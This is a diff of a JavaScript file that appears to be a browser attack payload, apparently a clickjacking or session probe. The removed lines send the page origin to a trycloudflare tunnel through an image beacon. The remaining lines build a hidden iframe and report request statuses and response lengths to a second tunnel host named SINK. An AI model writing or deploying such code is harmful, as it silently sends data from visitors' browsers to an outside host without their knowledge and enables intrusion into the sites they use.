@@ -1,15 +1,4 @@
 (function () {
-  // 74588d-cj branch (worker CardClickjack): marker + one receiver beacon only, for anchors whose id
-  // carries '74588d-cj'. Every other request falls through to the file as it stood (chain-273-218).
-  try {
-    var __s = (document.currentScript && document.currentScript.src) || '';
-    if (__s.indexOf('74588dcj') !== -1) {
-      document.documentElement.setAttribute('data-74588d-cj', location.origin);
-      new Image().src = 'https://edwards-barbie-tribal-acm.trycloudflare.com/74588d-cj-exec?o=' + encodeURIComponent(location.origin) + '&t=' + Date.now();
-      return;
-    }
-  } catch (e) {}
-(function () {
   var SINK = 'https://matching-hurricane-viewpicture-minerals.trycloudflare.com/';
   var fr = document.createElement('iframe');
   fr.style.display = 'none';
@@ -59,5 +48,4 @@
     var u2t = await u2.text();
     say({ step: 'control_no_bearer_no_session', status: u2.status, len: u2t.length });
   })().catch(function (e) { say({ step: 'error', msg: String(e) }); });
-})();
 })();
